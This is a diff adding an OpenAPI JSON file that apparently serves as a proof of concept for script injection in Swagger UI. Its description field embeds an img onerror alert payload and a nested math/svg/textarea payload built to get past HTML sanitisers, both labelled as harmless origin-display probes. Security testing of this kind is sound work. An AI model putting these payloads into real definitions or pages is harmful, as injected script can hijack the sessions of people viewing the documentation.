@@ -1,0 +1,25 @@
+{
+  "openapi": "3.0.3",
+  "info": {
+    "title": "UFABC Next - JSON OpenAPI validation",
+    "version": "1.0.0",
+    "description": "JSON marker: this remote OpenAPI definition was loaded and rendered by Swagger UI. The following harmless probes display only the current page origin if script execution occurs; they do not transmit data.\n\n<img src=\"invalid-image-for-xss-test\" onerror=\"alert('XSS JSON probe: ' + location.origin)\">\n\n<math><mtext><option><FAKEFAKE><option></option><mglyph><svg><mtext><textarea><a title=\"</textarea><img src='#' onerror='alert(\"XSS JSON probe: \" + location.origin)'>\">"
+  },
+  "servers": [
+    {
+      "url": "https://example.invalid"
+    }
+  ],
+  "paths": {
+    "/validation-only": {
+      "get": {
+        "summary": "Display-only validation operation",
+        "responses": {
+          "200": {
+            "description": "Display-only response"
+          }
+        }
+      }
+    }
+  }
+}
